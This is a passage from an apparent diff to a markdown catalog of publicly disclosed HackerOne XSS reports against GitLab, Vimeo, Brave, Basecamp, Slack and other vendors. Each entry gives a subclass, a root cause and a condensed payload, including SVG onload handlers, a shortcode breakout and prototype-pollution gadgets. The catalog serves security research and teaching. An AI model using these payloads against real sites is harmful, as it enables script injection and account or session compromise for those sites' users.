+    - Subclass: CSP bypass / misconfiguration
+    - Payload: GitLab CI stored XSS: job/dependency NAMES in `.html_safe` build `failure_message`; `<iframe srcdoc>` fires despite CSP.
+    - Root cause: stored field rendered with `.html_safe` / `v-safe-html` with no output encoding; attacker value survives into executable markup
+    - Year: 2020
+
+295. **Udemy — Reflected XSS and/or malicious redirection via JWPlayer 6 configuration modification** (H1 #95640 · [#95640](https://hackerone.com/reports/95640))
+    - Subclass: reflected/stored XSS
+    - Payload: JWPlayer `params[vars][logo][link]=data:text/html;base64,...` setup() var injection → clickable logo JS.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2015
+
+296. **Vimeo — XSS on player.vimeo.com without user interaction and vimeo.com with user interaction** (H1 #96229 · [#96229](https://hackerone.com/reports/96229))
+    - Subclass: reflected/stored XSS
+    - Payload: `window.name` carrier past length limit: `<svg onload=eval(name)>` + attacker iframe sets name.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2015
+
+297. **Brave Software — Arbitrary file download via "Save .torrent file" option can lead to Client RCE and XSS** (H1 #963155 · [#963155](https://hackerone.com/reports/963155))
+    - Subclass: reflected/stored XSS
+    - Payload: Referer-gated download smuggling: `.torrent` only with Referer, else `.bat` → RCE/XSS on localhost.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+298. **Automattic — Stored XSS on https://app.crowdsignal.com/surveys/[Survey-Id]/question - Bypass** (H1 #974271 · [#974271](https://hackerone.com/reports/974271))
+    - Subclass: stored XSS
+    - Payload: `[dailymotion id=x8oma9"><svg/onload=prompt(1)>]` media-embed shortcode param → stored XSS.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+299. **Slack — File upload XSS (Java applet) on http://slackatwork.com/** (H1 #97657 · [#97657](https://hackerone.com/reports/97657))
+    - Subclass: reflected/stored XSS
+    - Payload: legacy Java Applet `.class`/`.jar` served as `image/jpeg` → active content from trusted origin.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2015
+
+300. **Acronis — XSS on https://partners.acronis.com/** (H1 #979204 · [#979204](https://hackerone.com/reports/979204))
+    - Subclass: DOM XSS
+    - Payload: `\uXXXX`-escape bypass of HTML-encoding in DOM element-creation flow.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2020
+
+301. **Algolia — Stored XSS on https://www.algolia.com/realtime-search-demo/*** (H1 #98012 · [#98012](https://hackerone.com/reports/98012))
+    - Subclass: DOM XSS (document.write sink)
+    - Payload: Cloudflare bypass via payload in param NAME: `'+document.write\`${unescape...}\`+'` in generated-demo JS.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2015
+
+302. **Basecamp — HEY.com email stored XSS** (H1 #982291 · [#982291](https://hackerone.com/reports/982291))
+    - Subclass: delivery via CSRF
+    - Payload: CSS octal-escape style bypass `url(cid://\00003c...)` → inject `<form>` + Stimulus `data-controller` CSRF auto-submit, no `<script>`.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2020
+
+303. **HackerOne — Reflected XSS on www.hackerone.com via Wistia embed code** (H1 #986386 · [#986386](https://hackerone.com/reports/986386))
+    - Subclass: CSP bypass / misconfiguration
+    - Payload: Wistia `?__proto__.innerHTML=` prototype pollution → `elem.fromObject` gadget XSS; CSP bypass via `*.cloudflare.com` angular.js in srcdoc `ng-csp` iframe.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2020
+
+304. **Brave Software — Universal XSS through FIDO U2F register from subframe** (H1 #993670 · [#993670](https://hackerone.com/reports/993670))
+    - Subclass: postMessage handler (missing origin check)
+    - Payload: Brave iOS U2F postMessage (no origin check) → `version` param into `evaluateJavaScript` → UXSS on top frame.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+305. **Elastic — Prototype Pollution leads to XSS on https://blog.swiftype.com/#__proto__[asd]=alert(document…** (H1 #998398 · [#998398](https://hackerone.com/reports/998398))
+    - Subclass: reflected/stored XSS
+    - Payload: Swiftype `#__proto__[asd]=alert(1)` deparam-in-hash pollution → `$.each(config.install.hooks, eval)` gadget.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+306. **Nextcloud — XSS in PDF Viewer** (H1 #819863 · [#819863](https://hackerone.com/reports/819863))
+    - Subclass: reflected/stored XSS
+    - Payload: PDF.js viewer XSS (CVE-2018-5158): crafted PDF executes JS in in-app viewer, Safari/Firefox only (not Chrome).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+307. **Basecamp — stored XSS in hey.com message content** (H1 #988272 · [#988272](https://hackerone.com/reports/988272))
+    - Subclass: reflected/stored XSS
+    - Payload: `<svg><![CDATA[>` opening-construct mXSS breakout (foreign-content state mutation) vs `]]>`-closing escape; HEY email sanitizer evades on store.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2020
